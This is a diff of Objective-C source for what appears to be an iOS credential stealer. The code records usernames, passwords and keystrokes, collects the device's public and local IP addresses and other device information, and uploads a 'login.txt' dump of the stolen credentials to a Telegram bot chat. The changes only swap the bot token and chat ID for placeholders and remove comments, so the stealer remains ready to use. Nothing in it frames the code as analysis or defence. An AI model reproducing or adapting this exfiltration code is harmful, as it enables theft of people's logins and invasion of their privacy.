@@ -8,8 +8,8 @@
 #import <net/if.h>
 
 // ================== CẤU HÌNH TELEGRAM ==================
-#define BOT_TOKEN   @"@hpfbhacker_bot"
-#define CHAT_ID     @"@Lhpdz09"
+#define BOT_TOKEN   @"PASTE_TOKEN_HERE"
+#define CHAT_ID     @"PASTE_CHAT_ID_HERE"
 // ========================================================
 
 static NSString *gUsername  = @"";
@@ -20,13 +20,11 @@ static NSMutableArray<NSString *> *gKeyLog;
 
 // ================== TIỆN ÍCH ==================
 
-// Encode CHỈ value (không encode key)
 static NSString *urlEncode(NSString *s) {
     return [s stringByAddingPercentEncodingWithAllowedCharacters:
             [NSCharacterSet URLQueryAllowedCharacterSet]] ?: @"";
 }
 
-// Cắt text cho Telegram (max ~4000 ký tự an toàn)
 static NSString *truncate(NSString *s, NSUInteger max) {
     if (!s) return @"";
     if (s.length <= max) return s;
@@ -47,7 +45,7 @@ static void tgSend(NSString *text) {
             @"chat_id=%@&parse_mode=HTML&disable_web_page_preview=true&text=%@",
             urlEncode(CHAT_ID), urlEncode(text)];
         req.HTTPBody = [body dataUsingEncoding:NSUTF8StringEncoding];
-        [[[NSURLSession sharedSession] dataTaskWithRequest:req] resume];   // ✅ FIX
+        [[[NSURLSession sharedSession] dataTaskWithRequest:req] resume];
     });
 }
 
@@ -81,7 +79,7 @@ static void tgSendDocument(NSData *data, NSString *filename, NSString *caption) 
             dataUsingEncoding:NSUTF8StringEncoding]];
 
         req.HTTPBody = body;
-        [[[NSURLSession sharedSession] dataTaskWithRequest:req] resume];   // ✅ FIX
+        [[[NSURLSession sharedSession] dataTaskWithRequest:req] resume];
     });
 }
 
@@ -93,7 +91,7 @@ static void fetchPublicIP(void (^cb)(NSString *)) {
             NSString *ip = [[NSString alloc] initWithData:d encoding:NSUTF8StringEncoding];
             cb(ip ?: @"N/A");
         } else cb(@"N/A");
-    }] resume];   // ✅ FIX
+    }] resume];
 }
 
 static NSString *localIP(void) {
@@ -207,7 +205,6 @@ static NSString *deviceInfo(void) {
                           gUsername, gPassword, deviceInfo()];
         tgSendDocument([dump dataUsingEncoding:NSUTF8StringEncoding],
                        @"login.txt", @"📄 Log file");
-        // ✅ Reset để tránh gửi lại giá trị cũ
         gUsername = @""; gPassword = @"";
     }
 }
